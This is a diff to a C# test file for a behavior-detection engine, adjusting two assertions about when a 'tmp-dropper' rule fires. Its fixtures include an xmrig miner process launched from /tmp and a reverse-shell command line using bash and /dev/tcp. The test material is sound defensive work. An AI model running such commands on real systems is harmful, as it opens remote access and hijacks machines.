@@ -899,7 +899,10 @@ var m0 = DateTime.UtcNow;
     var engine = new BehaviorEngine(MalwareOptions());
     var processEvent = new ProcessEvent(2001, 1, "init", "xmrig", "/tmp/xmrig", "/tmp", 1000, "/tmp/xmrig --donate", m0);
     var processAlerts = engine.Process(processEvent, m0);
-    Check("malware M1: dropper process event does not fire alone", processAlerts.Count == 0);
+    // The lone process event may legitimately fire non-root-only (uid=1000 from
+    // /tmp); the assertion is that the tmp-dropper rule — which needs a Net
+    // event to satisfy its condition — does not fire on the process event alone.
+    Check("malware M1: dropper process event does not fire alone", processAlerts.All(a => a.RuleName != "tmp-dropper"));
 
     var netEvent = new NetEvent(2001, "10.0.0.5:41000", "203.0.113.9", 7777, "SYN-SENT", m0.AddSeconds(1));
     var netAlerts = engine.Process(netEvent, m0.AddSeconds(1));
@@ -947,7 +950,11 @@ var m0 = DateTime.UtcNow;
     var engine = new BehaviorEngine(MalwareOptions());
     var revshellEvent = new ProcessEvent(2006, 1, "init", "bash", "/tmp/revshell", "/tmp", 1000, "bash -i >& /dev/tcp/10.0.0.5/4444 0>&1", m0);
     var revshellAlerts = engine.Process(revshellEvent, m0);
-    Check("malware M5: reverse shell from /tmp fires tmp-dropper (when net event follows)", revshellAlerts.Count == 0);
+    // The lone process event may legitimately fire shell-spawn (a bash process)
+    // and non-root-only (uid=1000 from /tmp); the assertion is that the
+    // tmp-dropper rule — which needs a Net event to satisfy its condition —
+    // does not fire on the process event alone.
+    Check("malware M5: reverse shell from /tmp fires tmp-dropper (when net event follows)", revshellAlerts.All(a => a.RuleName != "tmp-dropper"));
 
     var revshellNet = new NetEvent(2006, "10.0.0.5:4444", "10.0.0.5", 4444, "SYN-SENT", m0.AddSeconds(1));
     var revshellNetAlerts = engine.Process(revshellNet, m0.AddSeconds(1));
